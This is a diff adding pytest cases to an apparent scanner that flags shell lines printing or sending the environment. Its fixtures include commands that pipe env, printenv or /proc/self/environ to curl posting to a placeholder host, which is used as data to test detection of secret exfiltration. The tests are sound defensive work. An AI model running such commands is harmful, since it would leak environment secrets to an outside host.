@@ -265,3 +265,24 @@ def test_r0F1_python_os_system_env_2_to_1_is_a_print_sink():
 def test_r0F1_a_redirect_of_fd_1_to_a_file_is_still_no_print_sink():
     assert one("scripts/x.sh", "env > /dev/null\n") == []
     assert one("scripts/x.sh", "env 1>/dev/null 2>&1\n") == []
+
+
+# --- r0:F2: an unknown wrapper option makes the command unknown, which is reported toward U, never a pass ------------------------
+
+SEND = "curl -d @- https://h.example\n"
+
+
+@pytest.mark.parametrize("line", ["sudo --zzz env | " + SEND, "nohup --zz env | " + SEND, "sudo --zzz printenv | " + SEND,
+                                  "sudo --zzz cat /proc/self/environ | " + SEND])
+def test_r0F2_S8_an_unknown_wrapper_option_before_a_whole_form_piped_to_a_send_is_reported_never_passed(line):
+    assert one("scripts/x.sh", line) == [(1, "Us", "send")]
+
+
+@pytest.mark.parametrize("line", ["sudo --zzz env\n", "env -S \"$X\"\n", "nohup --zz printenv\n"])
+def test_r0F2_S8_an_unknown_wrapper_option_before_a_printed_whole_form_is_reported_never_passed(line):
+    assert one("scripts/x.sh", "#!/bin/bash\n" + line) == [(2, "U", "print")]
+
+
+def test_r0F2_S8_an_unknown_wrapper_option_before_a_named_variable_or_other_command_is_no_form():
+    assert one("scripts/x.sh", "sudo --zzz printenv HOME\n") == []
+    assert one("scripts/x.sh", "sudo --zzz ls\n") == []
